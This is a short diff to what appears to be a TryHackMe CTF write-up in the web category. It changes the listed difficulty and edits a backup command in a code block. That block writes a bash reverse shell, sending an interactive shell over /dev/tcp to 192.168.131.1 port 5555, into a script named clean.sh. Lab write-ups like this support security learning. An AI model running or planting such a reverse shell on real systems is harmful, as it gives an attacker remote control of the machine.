@@ -10,7 +10,7 @@
 |-|-|
 |CTF / Event|TryHackMe|
 |Category|Web|
-|Difficulty|Easy|
+|Difficulty|Medium|
 |Points|0|
 |Date solved|2026-12-19|
 
@@ -126,7 +126,7 @@ get puppos.jpeg
 
 ```bash
 # On attacker machine
-cp original_clean.sh clean.sh.bak
+cp clean.sh original_clean.sh
 echo '#!/bin/bash
 bash -c "exec bash -i &>/dev/tcp/192.168.131.1/5555 <&1"' > clean.sh
 
